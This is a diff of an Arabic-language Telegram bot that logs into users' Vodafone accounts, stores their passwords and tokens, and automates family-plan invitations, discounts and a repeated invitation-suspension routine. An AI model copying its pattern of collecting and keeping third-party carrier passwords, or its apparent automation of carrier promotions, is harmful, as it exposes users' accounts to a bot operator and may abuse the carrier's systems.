                 await show_family_screen(update, user_id, context)
             else:
-                await update.message.reply_text("❌ فشل قبول الدعوة", parse_mode=None)
-            del user_states[user_id]
+                await update.effective_chat.send_message("❌ فشل قبول الدعوة")
+            user_states.pop(user_id, None)
         except Exception as e:
-            await update.message.reply_text(f"❌ خطأ: {str(e)}", parse_mode=None); del user_states[user_id]
+            await update.effective_chat.send_message(f"❌ خطأ: {str(e)}"); user_states.pop(user_id, None)
 
     elif state == 'invite_phone':
-        member_phone, percentage = text, state_data.get('percentage')
+        member_phone = _normalize_arabic_digits(text)
+        percentage = state_data.get('percentage')
         valid, msg = validate_phone(member_phone)
         if not valid:
             await update.message.reply_text(f"{msg}\nأعد إرسال رقم العضو الصحيح:")
             return
         owner = get_user(user_id)
         if not owner:
-            await show_login_screen(update, user_id, context); del user_states[user_id]; return
+            await show_login_screen(update, user_id, context); user_states.pop(user_id, None); return
         if await send_invitation(owner['access_token'], owner['phone'], member_phone, percentage):
             await update.message.reply_text(f"✅ تم إرسال الدعوة إلى {member_phone}", parse_mode=None)
         else:
             await update.message.reply_text("❌ فشل إرسال الدعوة", parse_mode=None)
-        del user_states[user_id]
+        user_states.pop(user_id, None)
         await show_family_screen(update, user_id, context)
 
     elif state == 'switch_account_ask':
         new_phone, password = state_data.get('new_phone'), text
+        await safe_delete_message(update.message)
+        wait_msg = await update.effective_chat.send_message("🔄 جاري التبديل والتعرف على اسم الحساب...")
         try:
             token, expiry = await login_vodafone(new_phone, password)
-            fallback_name = update.effective_user.first_name if update.effective_user and update.effective_user.first_name else "VF-app"
+            fallback_name = update.effective_user.first_name if update.effective_user and update.effective_user.first_name else "صديقي"
             acc_name = await fetch_vodafone_customer_name(token, new_phone, fallback_name)
             save_user(user_id, new_phone, token, expiry, acc_name)
             save_password(user_id, new_phone, password, 72)
-            await update.message.reply_text(f"✅ أهلاً بيك يـ {acc_name}، تم التبديل إلى الرقم {new_phone} بنجاح 🎉", parse_mode=None)
-            del user_states[user_id]
-            await show_main_menu(update, user_id, context)
+            QUICK_DASH_CACHE.pop(new_phone, None)
+            try:
+                await wait_msg.edit_text(f"✅ أهلاً بيك يـ {acc_name}، تم التبديل إلى الرقم {new_phone} بنجاح 🎉")
+            except Exception:
+                pass
+            user_states.pop(user_id, None)
+            await show_main_menu(update, user_id, context, force_refresh=True)
         except Exception as e:
-            await update.message.reply_text(f"❌ فشل التبديل: {str(e)}", parse_mode=None); del user_states[user_id]
-
+            try:
+                await wait_msg.edit_text(f"❌ فشل التبديل: {str(e)}")
+            except Exception:
+                await update.effective_chat.send_message(f"❌ فشل التبديل: {str(e)}")
+            user_states.pop(user_id, None)
 
     else:
         await send_message(update, user_id, "حدث خطأ. استخدم /start للبدء من جديد.")
-        if user_id in user_states:
-            del user_states[user_id]
+        user_states.pop(user_id, None)
 
 # ================== معالج الأزرار التفاعلية ==================
 async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     data, user_id = query.data, query.from_user.id
+
+    # تنبيه خاص عند تبديل وضع البوت قبل الإجابة على الـ callback
+    if data == "admin_toggle_mode" and is_admin(user_id):
+        new_mode_text = 'مدفوع 🔒' if is_free_mode() else 'مجاني 🔓'
+        await query.answer(f"✅ تم التبديل إلى الوضع: {new_mode_text}", show_alert=True)
+        await admin_toggle_mode_callback(update, context)
+        return
+
+    await query.answer()
+
     if MAINTENANCE_MODE and not is_admin(user_id):
         await query.edit_message_text("🛠️ البوت في وضع الصيانة.", parse_mode=None); return
     if is_user_banned(user_id):
         await query.edit_message_text("🚫 محظور.", parse_mode=None); return
     record_user_activity(user_id)
+
+    if data == "sendonly_stop_btn":
+        stop_event = context.user_data.get('sendonly_stop_event')
+        if stop_event and not stop_event.is_set():
+            stop_event.set()
+            await query.message.reply_text("⏹️ جاري إيقاف عملية تعليق الدعوتين فوراً...", reply_markup=ReplyKeyboardRemove(), parse_mode=None)
+        return
 
     if data.startswith("admin_"):
         if not is_admin(user_id):
@@ -3163,7 +3781,6 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         elif data == "admin_users": await admin_users_callback(update, context)
         elif data == "admin_broadcast": await admin_broadcast_start(update, context)
         elif data == "admin_subs_menu": await admin_subs_menu(update, context)
-        elif data == "admin_toggle_mode": await admin_toggle_mode_callback(update, context)
         elif data == "admin_add_sub": await admin_add_sub_start(update, context)
         elif data == "admin_remove_sub": await admin_remove_sub_start(update, context)
         elif data == "admin_list_subs": await admin_list_subs_callback(update, context)
@@ -3176,12 +3793,13 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     if data == "another_account":
-        # إنهاء الجلسة النشطة فقط مع الإبقاء على الأرقام والتوكنات المحفوظة.
+        current_u = get_user(user_id)
+        if current_u:
+            QUICK_DASH_CACHE.pop(current_u['phone'], None)
         delete_user(user_id)
         user_states.pop(user_id, None)
         for key in ("rocket_members", "flex_discount_offer", "flex_discount_token", "packages_pending_flex", "packages_convert14_confirm"):
             context.user_data.pop(key, None)
-        # لا تحذف رسالة الزر الحالية قبل تعديلها؛ امسح بقية الرسائل فقط.
         current_message_id = query.message.message_id if query.message else None
         if current_message_id is not None:
             user_messages[user_id] = [mid for mid in user_messages.get(user_id, []) if mid != current_message_id]
@@ -3191,9 +3809,17 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     if data == "main_menu":
+        user_states.pop(user_id, None)
         context.user_data.pop('flex_discount_offer', None)
         context.user_data.pop('flex_discount_token', None)
         await show_main_menu(update, user_id, context); return
+
+    if data == "refresh_main_menu":
+        user_states.pop(user_id, None)
+        await show_main_menu(update, user_id, context, force_refresh=True); return
+
+    if data == "show_line_info":
+        await show_line_info_screen(update, user_id, context); return
 
     if data == "refresh_family":
         try:
@@ -3204,46 +3830,38 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await show_family_screen(update, user_id, context); return
 
     if data == "internet_packages_menu":
-        await show_internet_packages_menu(update, user_id, context)
-        return
+        await show_internet_packages_menu(update, user_id, context); return
 
     if data == "internet_subscriptions_info":
         if not await require_subscription_or_free(update, context, is_callback=True, query=query):
             return
-        await _show_current_internet_subscriptions(update, user_id, context, cancellation_mode=False)
-        return
+        await _show_current_internet_subscriptions(update, user_id, context, cancellation_mode=False); return
 
     if data in {"internet_extreme_info", "internet_plus_info", "internet_report_info", "internet_cancel_info"}:
         if not await require_subscription_or_free(update, context, is_callback=True, query=query):
             return
         user = await ensure_valid_session(update, user_id)
         if not user:
-            await show_login_screen(update, user_id, context)
-            return
+            await show_login_screen(update, user_id, context); return
         section = {
             "internet_extreme_info": "extreme",
             "internet_plus_info": "plus",
             "internet_report_info": "report",
             "internet_cancel_info": "cancel",
         }[data]
-        await show_internet_package_info(update, user_id, section, context)
-        return
+        await show_internet_package_info(update, user_id, section, context); return
 
     if data.startswith("internet_sub_cancel_confirm_"):
-        await _handle_internet_subscription_cancel(update, context, confirm=True)
-        return
+        await _handle_internet_subscription_cancel(update, context, confirm=True); return
 
     if data.startswith("internet_sub_cancel_"):
-        await _handle_internet_subscription_cancel(update, context, confirm=False)
-        return
+        await _handle_internet_subscription_cancel(update, context, confirm=False); return
 
     if data.startswith("internet_pkg_select_"):
-        await _handle_internet_package_selection(update, context, confirm=False)
-        return
+        await _handle_internet_package_selection(update, context, confirm=False); return
 
     if data.startswith("internet_pkg_confirm_"):
-        await _handle_internet_package_selection(update, context, confirm=True)
-        return
+        await _handle_internet_package_selection(update, context, confirm=True); return
 
     if data == "show_consumption":
         await show_consumption(update, user_id, context); return
@@ -3255,7 +3873,7 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if data.startswith("use_num_"):
         num = data[8:]
         if num not in get_saved_numbers(user_id):
-            await query.answer("❌ هذا الرقم غير موجود ضمن أرقامك المحفوظة.", show_alert=True)
+            await query.edit_message_text("❌ هذا الرقم غير موجود ضمن أرقامك المحفوظة.", parse_mode=None)
             return
         token = get_valid_token(user_id, num)
         exp_dt = None
@@ -3273,12 +3891,13 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
         if token and exp_dt:
             acc_name = get_saved_account_name(user_id, num)
-            if not acc_name:
-                fallback_name = query.from_user.first_name if query.from_user and query.from_user.first_name else "VF-app"
+            if not acc_name or acc_name in GENERIC_ACCOUNT_NAMES:
+                fallback_name = query.from_user.first_name if query.from_user and query.from_user.first_name else "صديقي"
                 acc_name = await fetch_vodafone_customer_name(token, num, fallback_name)
             save_user(user_id, num, token, exp_dt, acc_name)
-            await query.edit_message_text(f" أهلاً بيك يـ {acc_name}، تم  تسجيل دخول {num} بنجاح ✅", parse_mode=None)
-            await show_main_menu(update, user_id, context)
+            QUICK_DASH_CACHE.pop(num, None)
+            await query.edit_message_text(f"أهلاً بيك يـ {acc_name}، تم تسجيل دخول {num} بنجاح ✅", parse_mode=None)
+            await show_main_menu(update, user_id, context, force_refresh=True)
         else:
             user_states[user_id] = {'state': 'switch_account_ask', 'new_phone': num}
             await query.edit_message_text(f"🔐 أدخل كلمة مرور الرقم {num}:", parse_mode=None)
@@ -3287,6 +3906,7 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if data.startswith("del_num_"):
         num = data[8:]
         delete_saved_number(user_id, num)
+        QUICK_DASH_CACHE.pop(num, None)
         with get_db_connection() as conn:
             conn.execute("DELETE FROM saved_tokens WHERE user_id = ? AND number = ?", (user_id, num))
             conn.commit()
@@ -3300,29 +3920,28 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if not user:
             await query.edit_message_text("الرجاء تسجيل الدخول أولاً.", parse_mode=None); return
         if action == 'edit':
-            if await update_quota(user['access_token'], user['phone'], confirm_data.get('member_phone'), confirm_data.get('percent')):
-                await query.answer("✅ تم التعديل", show_alert=True); await show_family_screen(update, user_id, context)
-            else:
-                await query.answer("❌ فشل التعديل", show_alert=True)
-            del user_states[user_id]
+            ok = await update_quota(user['access_token'], user['phone'], confirm_data.get('member_phone'), confirm_data.get('percent'))
+            user_states.pop(user_id, None)
+            await query.edit_message_text("✅ تم تعديل النسبة بنجاح" if ok else "❌ فشل تعديل النسبة", parse_mode=None)
+            if ok:
+                await show_family_screen(update, user_id, context)
         elif action == 'delete':
-            if await remove_member(user['access_token'], user['phone'], confirm_data.get('member_phone')):
-                await query.answer("✅ تم الحذف", show_alert=True); await show_family_screen(update, user_id, context)
-            else:
-                await query.answer("❌ فشل الحذف", show_alert=True)
-            del user_states[user_id]
+            ok = await remove_member(user['access_token'], user['phone'], confirm_data.get('member_phone'))
+            user_states.pop(user_id, None)
+            await query.edit_message_text("✅ تم حذف الفرد بنجاح" if ok else "❌ فشل حذف الفرد", parse_mode=None)
+            if ok:
+                await show_family_screen(update, user_id, context)
         elif action == 'cancel_invite':
-            if await cancel_invitation(user['access_token'], user['phone'], confirm_data.get('member_phone')):
-                await query.answer("✅ تم الإلغاء", show_alert=True); await show_family_screen(update, user_id, context)
-            else:
-                await query.answer("❌ فشل الإلغاء", show_alert=True)
-            del user_states[user_id]
+            ok = await cancel_invitation(user['access_token'], user['phone'], confirm_data.get('member_phone'))
+            user_states.pop(user_id, None)
+            await query.edit_message_text("✅ تم إلغاء الدعوة بنجاح" if ok else "❌ فشل إلغاء الدعوة", parse_mode=None)
+            if ok:
+                await show_family_screen(update, user_id, context)
         return
 
     if data == "confirm_no":
-        if user_id in user_states:
-            del user_states[user_id]
-        await query.answer("❌ تم الإلغاء", show_alert=True)
+        user_states.pop(user_id, None)
+        await query.edit_message_text("❌ تم إلغاء العملية.", parse_mode=None)
         await show_family_screen(update, user_id, context); return
 
     if data == "sendonly_menu":
@@ -3363,7 +3982,6 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             return
         await execute_convert14_service(update, user_id, context); return
 
-    # معالجات خصم فليكس (التفعيل اللحظي + حجز 12:01 منتصف الليل)
     if data == "flex_discount":
         if not await require_subscription_or_free(update, context, is_callback=True, query=query):
             return
@@ -3387,7 +4005,6 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if data == "flex_discount_cancel":
         context.user_data.pop('flex_discount_offer', None)
         context.user_data.pop('flex_discount_token', None)
-        await query.answer("❌ تم الإلغاء")
         await show_main_menu(update, user_id, context); return
 
     if data == "add_two_days":
@@ -3400,7 +4017,7 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             return
         member_phone = data[len("add_two_days_member_"):]
         if not re.fullmatch(r"01\d{9}", member_phone):
-            await query.answer("❌ رقم غير صالح", show_alert=True); return
+            await query.edit_message_text("❌ رقم غير صالح", parse_mode=None); return
         if get_valid_token(user_id, member_phone) or get_saved_password(user_id, member_phone):
             await add_two_days(update, user_id, context, target_phone=member_phone)
             return
@@ -3446,7 +4063,6 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         )
     elif data.startswith("accept_"):
         member_phone = data[7:]
-        # إذا كان للعضو توكن صالح أو باسورد محفوظ، يقبل الدعوة فوراً بدون طلب الباسورد مرة ثانية
         member_tok = get_valid_token(user_id, member_phone)
         if not member_tok:
             saved_mem_pass = get_saved_password(user_id, member_phone)
@@ -3458,7 +4074,7 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
                     member_tok = None
         if member_tok:
             if await accept_invitation(member_tok, member_phone, user['phone']):
-                await query.answer(f"✅ تم قبول الدعوة للرقم {member_phone} تلقائياً!", show_alert=True)
+                await query.edit_message_text(f"✅ تم قبول الدعوة للرقم {member_phone} تلقائياً!", parse_mode=None)
                 await show_family_screen(update, user_id, context)
                 return
         user_states[user_id] = {'state': 'accept_password', 'member_phone': member_phone}
@@ -3477,7 +4093,6 @@ async def post_init(app: Application):
         BotCommand("help", "مساعدة"),
         BotCommand("admin", "لوحة الأدمن")
     ])
-    # إطلاق محرك جدولة خصم فليكس (12:01 منتصف الليل) في الخلفية
     asyncio.create_task(midnight_discount_scheduler_loop(app))
 
 async def post_shutdown(app: Application):
@@ -3487,9 +4102,8 @@ async def post_shutdown(app: Application):
 
 def main():
     if not BOT_TOKEN:
-        raise RuntimeError("لم يتم ضبط BOT_TOKEN. أضف توكنًا جديدًا في متغيرات البيئة بعد إلغاء التوكن المكشوف.")
+        raise RuntimeError("لم يتم ضبط BOT_TOKEN. أضف توكن البوت في متغيرات البيئة.")
     init_db()
-    # تفعيل concurrent_updates لتحمل الضغط العالي جداً بدون أي تهنيج
     app = (
         Application.builder()
         .token(BOT_TOKEN)
@@ -3499,7 +4113,10 @@ def main():
         .build()
     )
     sendonly_conv = ConversationHandler(
-        entry_points=[CommandHandler('sendonly', sendonly_menu), CallbackQueryHandler(sendonly_menu, pattern='^sendonly_menu$')],
+        entry_points=[
+            CommandHandler('sendonly', sendonly_menu),
+            CallbackQueryHandler(sendonly_menu, pattern='^sendonly_menu$')
+        ],
         states={
             SENDONLY_SELECT_OWNER: [CallbackQueryHandler(sendonly_select_owner, pattern='^(sendonly_use_current|sendonly_owner_|sendonly_manual)$')],
             SENDONLY_OWNER_PASSWORD: [MessageHandler(filters.TEXT & ~filters.COMMAND, sendonly_owner_password)],
@@ -3508,8 +4125,15 @@ def main():
             SENDONLY_MEMBER_NUM: [MessageHandler(filters.TEXT & ~filters.COMMAND, sendonly_member_number)],
             SENDONLY_PERCENTAGE: [CallbackQueryHandler(sendonly_percentage_callback, pattern='^sendonly_perc_')],
             SENDONLY_COUNT: [CallbackQueryHandler(sendonly_count_callback, pattern='^sendonly_cnt_')],
+            SENDONLY_MAX_ATTEMPTS: [
+                CallbackQueryHandler(sendonly_attempts_callback, pattern='^sendonly_att_'),
+                MessageHandler(filters.TEXT & ~filters.COMMAND, sendonly_attempts_text),
+            ],
         },
-        fallbacks=[CommandHandler('cancel', cancel_command)],
+        fallbacks=[
+            CommandHandler('cancel', cancel_command),
+            CallbackQueryHandler(sendonly_back_to_main, pattern='^main_menu$')
+        ],
         allow_reentry=True
     )
     app.add_handler(CommandHandler("start", start))
@@ -3523,7 +4147,7 @@ def main():
     app.add_handler(MessageHandler(filters.Text("⏹️ إيقاف العملية"), stop_sendonly_process))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
     app.add_handler(CallbackQueryHandler(button_callback))
-    print("✅ البوت يعمل بنجاح - النسخة المطورة (Midnight Scheduler + Concurrent Updates)")
+    print("✅ البوت يعمل بنجاح - النسخة المطورة (Real Account Name + Max 15 Attempts + WAL Mode)")
     app.run_polling(drop_pending_updates=True)
 
 if __name__ == "__main__":
